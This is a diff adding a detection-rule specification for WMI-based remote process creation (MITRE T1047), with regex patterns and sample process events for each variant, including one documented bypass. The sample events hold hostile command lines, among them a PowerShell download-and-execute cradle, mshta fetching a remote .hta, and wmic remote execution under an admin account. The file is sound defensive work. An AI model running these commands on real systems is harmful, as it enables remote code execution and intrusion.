@@ -1,0 +1,114 @@
+# Behaviour spec: what a command sent over WMI starts on the target. rasd certify proves the rule fires on every
+# event of each variant, or prints one that slips past (docs/CERTIFY.md). Patterns are Python regular expressions
+# matched in full; {i:text} is text with each ASCII letter in either case.
+behaviour: >-
+  A WMI method call starts a program: Win32_Process.Create, called on the host itself or from another host, starts
+  its program under WmiPrvSE.exe, the process that carries out the call; wmic asks for the call on the caller.
+
+sources:
+  - id: attack-t1047
+    title: MITRE ATT&CK T1047, Windows Management Instrumentation (remote execution through Win32_Process.Create)
+    url: https://attack.mitre.org/techniques/T1047/
+  - id: win32-process-create
+    title: Microsoft Learn, Create method of the Win32_Process class (creates a new process)
+    url: https://learn.microsoft.com/windows/win32/cimwin32prov/create-method-in-class-win32-process
+  - id: wmiprvse
+    title: Microsoft Learn, Provider hosting and security (WMI providers run in WmiPrvSE.exe, the provider host)
+    url: https://learn.microsoft.com/windows/win32/wmisdk/provider-hosting-and-security
+  - id: wmic
+    title: Microsoft Learn, wmic (process call create, /node for a remote computer; the class path form path win32_process)
+    url: https://learn.microsoft.com/windows/win32/wmisdk/wmic
+  - id: impacket-wmiexec
+    title: Impacket, wmiexec.py (a semi-interactive shell through Win32_Process.Create, cmd.exe /Q /c with output to ADMIN$)
+    url: https://github.com/fortra/impacket/blob/master/examples/wmiexec.py
+
+define:
+  any: '[\s\S]*'
+  provider_host: '{any}\\{i:WmiPrvSE.exe}'
+  wmic: '.*\\{i:wmic.exe}'
+
+variants:
+  - name: The command interpreter under the provider host
+    why: >-
+      A command line sent through Win32_Process.Create is carried out by cmd under the provider host
+      [win32-process-create, wmiprvse]; wmiexec runs every command of its shell that way [impacket-wmiexec].
+    sources: [win32-process-create, wmiprvse, impacket-wmiexec, attack-t1047]
+    event:
+      ParentImage: '{provider_host}'
+      Image: '{any}\\{i:cmd.exe}'
+    examples:
+      - Image: 'C:\Windows\System32\cmd.exe'
+        CommandLine: 'cmd.exe /Q /c whoami /all 1> \\127.0.0.1\ADMIN$\__1702871234.56 2>&1'
+        ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe'
+      - Image: 'C:\Windows\System32\cmd.exe'
+        CommandLine: 'cmd.exe /c echo rasd_1a2b3c4d > "C:\ProgramData\rasd_1a2b3c4d\wmi_process_create\out.txt"'
+        ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe'
+
+  - name: PowerShell under the provider host
+    why: >-
+      wmic /node, Invoke-WmiMethod and Invoke-CimMethod start PowerShell on the target through the same method
+      [win32-process-create, attack-t1047].
+    sources: [win32-process-create, attack-t1047]
+    event:
+      ParentImage: '{provider_host}'
+      Image: '{any}\\(?:{i:powershell.exe}|{i:pwsh.exe})'
+    examples:
+      - Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString(''http://10.0.0.5/a'')"'
+        ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe'
+
+  - name: A script host or a signed proxy binary under the provider host
+    why: >-
+      wscript, cscript, mshta, rundll32, regsvr32, certutil and bitsadmin run or fetch code for whoever starts them,
+      and the method starts any of them [win32-process-create, attack-t1047].
+    sources: [win32-process-create, attack-t1047]
+    event:
+      ParentImage: '{provider_host}'
+      Image: '{any}\\(?:{i:wscript.exe}|{i:cscript.exe}|{i:mshta.exe}|{i:rundll32.exe}|{i:regsvr32.exe}|{i:certutil.exe}|{i:bitsadmin.exe})'
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe C:\Users\Public\upd.dll,Start'
+        ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe'
+      - Image: 'C:\Windows\System32\mshta.exe'
+        CommandLine: 'mshta.exe http://10.0.0.5/a.hta'
+        ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe'
+
+  - name: wmic asking WMI to create a process, locally or on another host
+    why: >-
+      wmic's process alias, or the class path win32_process, with call create calls Win32_Process.Create, on the
+      local host or with /node on another [wmic, win32-process-create, attack-t1047].
+    sources: [wmic, win32-process-create, attack-t1047]
+    event:
+      Image: '{wmic}'
+      CommandLine: '{any}(?:{i:process}){any}{i:call}{any}{i:create}{any}'
+    examples:
+      - Image: 'C:\Windows\System32\wbem\WMIC.exe'
+        CommandLine: 'wmic /node:SRV12 /user:CORP\da-admin process call create "cmd.exe /c whoami > C:\Windows\Temp\o.txt"'
+      - Image: 'C:\Windows\System32\wbem\WMIC.exe'
+        CommandLine: 'wmic.exe /node:10.0.0.30 path win32_process call create "C:\Users\Public\svc.exe"'
+
+  - name: Another program started directly under the provider host
+    expect: bypass
+    why: >-
+      The method starts any executable it is given, with no shell between: one of Windows' own or a tool copied to
+      the target first [win32-process-create].
+    reason: >-
+      On the target the rule names the command interpreter, PowerShell, two script hosts and five proxy binaries.
+      Every other child of the provider host is also what management products start on purpose; a caller that used
+      wmic is read on its own host.
+    fix: >-
+      Nothing in one process record tells the two apart. The call's source does: the network logon on the target at
+      that moment (Security 4624, type 3) and whether its address is a management server.
+      queries/hunts/wmi_provider_host_children lists every program started under the provider host with the account
+      and the address of that logon, ranked by the host's own history.
+    sources: [win32-process-create]
+    event:
+      ParentImage: '{provider_host}'
+      Image: '[A-Za-z]:\\(?:{i:Windows}\\{i:System32}\\(?:{i:whoami}|{i:net}|{i:nltest}|{i:hostname}|{i:reg})|(?:{i:Users}\\{i:Public}|{i:Windows}\\{i:Temp}|{i:ProgramData})\\[A-Za-z0-9_-]+)\.{i:exe}'
+    examples:
+      - Image: 'C:\Windows\System32\whoami.exe'
+        CommandLine: 'whoami.exe /all'
+        ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe'
+      - Image: 'C:\Windows\Temp\agent.exe'
+        CommandLine: 'C:\Windows\Temp\agent.exe -connect 10.0.0.5'
+        ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe'
